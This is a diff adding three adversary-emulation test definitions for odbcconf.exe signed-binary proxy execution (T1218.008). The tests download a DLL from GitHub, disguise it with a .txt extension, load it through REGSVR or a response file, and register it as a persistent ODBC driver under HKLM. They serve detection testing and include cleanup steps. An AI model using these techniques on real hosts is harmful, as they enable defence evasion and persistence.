@@ -55,3 +55,96 @@ atomic_tests:
       cd "#{rsp_file_path}"
       odbcconf.exe -f "#{rsp_file_name}"
     name: command_prompt
+- name: Odbcconf.exe - Register a DLL with a Different File Extension
+  description: |
+    Copies a DLL to the Temp folder with the extension .txt and loads it with the REGSVR action of odbcconf.exe. Odbcconf does not
+    care about the extension, so a DLL can hide behind a harmless looking name.
+    Upon successful execution, odbcconf.exe is started and tries to load the file.
+  supported_platforms:
+  - windows
+  input_arguments:
+    dll_payload:
+      description: DLL to load
+      type: path
+      default: PathToAtomicsFolder\T1218.008\src\Win32\T1218-2.dll
+  dependency_executor_name: powershell
+  dependencies:
+  - description: |
+      T1218-2.dll must exist on disk at specified location (#{dll_payload})
+    prereq_command: |
+      if (Test-Path "#{dll_payload}") {exit 0} else {exit 1}
+    get_prereq_command: |
+      New-Item -Type Directory (split-path "#{dll_payload}") -ErrorAction ignore | Out-Null
+      Invoke-WebRequest "https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1218.008/src/Win32/T1218-2.dll" -OutFile "#{dll_payload}" -UseBasicParsing
+  executor:
+    command: |
+      copy /y "#{dll_payload}" "%TEMP%\T1218.008_readme.txt" >nul
+      odbcconf.exe /S /A {REGSVR "%TEMP%\T1218.008_readme.txt"}
+    cleanup_command: |
+      del /f /q "%TEMP%\T1218.008_readme.txt" >nul 2>&1
+    name: command_prompt
+- name: Odbcconf.exe - Install a Driver DLL with INSTALLDRIVER
+  description: |
+    Registers a DLL as ODBC driver with the INSTALLDRIVER action of odbcconf.exe, once with the extension .dll and once with the
+    extension .txt. The driver registration is a way to persist a DLL that is loaded by every application that uses the driver.
+    The cleanup command removes both driver entries from the registry.
+    Upon successful execution, odbcconf.exe is started twice and two entries exist below HKLM\SOFTWARE\ODBC\ODBCINST.INI.
+  supported_platforms:
+  - windows
+  input_arguments:
+    dll_payload:
+      description: DLL to load
+      type: path
+      default: PathToAtomicsFolder\T1218.008\src\Win32\T1218-2.dll
+  dependency_executor_name: powershell
+  dependencies:
+  - description: |
+      T1218-2.dll must exist on disk at specified location (#{dll_payload})
+    prereq_command: |
+      if (Test-Path "#{dll_payload}") {exit 0} else {exit 1}
+    get_prereq_command: |
+      New-Item -Type Directory (split-path "#{dll_payload}") -ErrorAction ignore | Out-Null
+      Invoke-WebRequest "https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1218.008/src/Win32/T1218-2.dll" -OutFile "#{dll_payload}" -UseBasicParsing
+  executor:
+    command: |
+      copy /y "#{dll_payload}" "%TEMP%\T1218.008_driver.dll" >nul
+      copy /y "#{dll_payload}" "%TEMP%\T1218.008_driver.txt" >nul
+      odbcconf.exe /S /A {INSTALLDRIVER "T1218.008 Atomic Driver A|Driver=%TEMP%\T1218.008_driver.dll|APILevel=2"}
+      odbcconf.exe /S /A {INSTALLDRIVER "T1218.008 Atomic Driver B|Driver=%TEMP%\T1218.008_driver.txt|APILevel=2"}
+    cleanup_command: |
+      reg delete "HKLM\SOFTWARE\ODBC\ODBCINST.INI\T1218.008 Atomic Driver A" /f >nul 2>&1
+      reg delete "HKLM\SOFTWARE\ODBC\ODBCINST.INI\T1218.008 Atomic Driver B" /f >nul 2>&1
+      reg delete "HKLM\SOFTWARE\ODBC\ODBCINST.INI\ODBC Drivers" /v "T1218.008 Atomic Driver A" /f >nul 2>&1
+      reg delete "HKLM\SOFTWARE\ODBC\ODBCINST.INI\ODBC Drivers" /v "T1218.008 Atomic Driver B" /f >nul 2>&1
+      del /f /q "%TEMP%\T1218.008_driver.dll" "%TEMP%\T1218.008_driver.txt" >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Odbcconf.exe - Load a Response File with a Different File Extension
+  description: |
+    Writes an odbcconf response file with the extension .txt instead of .rsp and runs it with "odbcconf.exe -f". The response file
+    loads a DLL with the REGSVR action.
+    Upon successful execution, odbcconf.exe is started and tries to load the DLL.
+  supported_platforms:
+  - windows
+  input_arguments:
+    dll_payload:
+      description: DLL to load
+      type: path
+      default: PathToAtomicsFolder\T1218.008\src\Win32\T1218-2.dll
+  dependency_executor_name: powershell
+  dependencies:
+  - description: |
+      T1218-2.dll must exist on disk at specified location (#{dll_payload})
+    prereq_command: |
+      if (Test-Path "#{dll_payload}") {exit 0} else {exit 1}
+    get_prereq_command: |
+      New-Item -Type Directory (split-path "#{dll_payload}") -ErrorAction ignore | Out-Null
+      Invoke-WebRequest "https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1218.008/src/Win32/T1218-2.dll" -OutFile "#{dll_payload}" -UseBasicParsing
+  executor:
+    command: |
+      copy /y "#{dll_payload}" "%TEMP%\T1218.008_rsp.dll" >nul
+      echo REGSVR %TEMP%\T1218.008_rsp.dll> "%TEMP%\T1218.008_response.txt"
+      odbcconf.exe -f "%TEMP%\T1218.008_response.txt"
+    cleanup_command: |
+      del /f /q "%TEMP%\T1218.008_rsp.dll" "%TEMP%\T1218.008_response.txt" >nul 2>&1
+    name: command_prompt
